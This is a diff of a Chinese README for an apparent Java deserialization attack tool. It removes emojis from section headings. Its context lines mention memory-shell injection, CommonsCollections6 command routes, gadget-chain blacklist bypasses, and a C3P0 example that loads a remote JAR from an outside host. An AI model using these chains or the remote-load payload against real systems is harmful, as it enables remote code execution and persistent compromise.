@@ -185,7 +185,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 ---
 
-## 1.1 🦄内存马
+## 1.1 内存马
 
 两种添加方式：
 
@@ -256,7 +256,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 ---
 
-## 1.2 👻 BeanShell1 与 Clojure 利用链的拓展
+## 1.2 BeanShell1 与 Clojure 利用链的拓展
 
 对于 `BeanShell1` 及 `Clojure` 这两个基于脚本语言解析的漏利用方式。
 
@@ -309,7 +309,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ---
 
-## 1.3 🐗C3P04的使用
+## 1.3 C3P04的使用
 
 * 远程加载 Jar 包
     * C3P04 'remoteJar-http://1.1.1.1.com/1.jar'
@@ -329,7 +329,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ---
 
-## 1.4 🐅SignedObject 二次反序列化 Gadget
+## 1.4 SignedObject 二次反序列化 Gadget
 
 用来进行某些场景的绕过（常见如 TemplatesImpl 黑名单，CTF 中常出现的 CC 无数组加黑名单等）
 
@@ -361,7 +361,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ---
 
-## 1.5 🕷️Deserialization路由
+## 1.5 Deserialization路由
 
 | Gadget                                      | 依赖                                                                                                                                                                                                                                                                         | ps            |
 |:--------------------------------------------|:---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------|---------------|
@@ -564,7 +564,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 }}
 ```
 
-## 1.6 🐣其他利用链拓展
+## 1.6 其他利用链拓展
 
 对于除了以上的利用链,使用的是 `TemplatesImpl` 类来实现。
 
@@ -576,7 +576,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 }}
 ```
 
-## 1.7 🐮任意自定义代码
+## 1.7 任意自定义代码
 
 对于使用了 `TemplatesImpl` 类来实现的链子来说，可以使用此方法
 
@@ -595,7 +595,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 }}
 ```
 
-## 1.8 🦜利用链探测
+## 1.8 利用链探测
 
 参考了 kezibei 师傅的 URLDNS 项目，实际情况可能有如下几种情况导致问题：
 
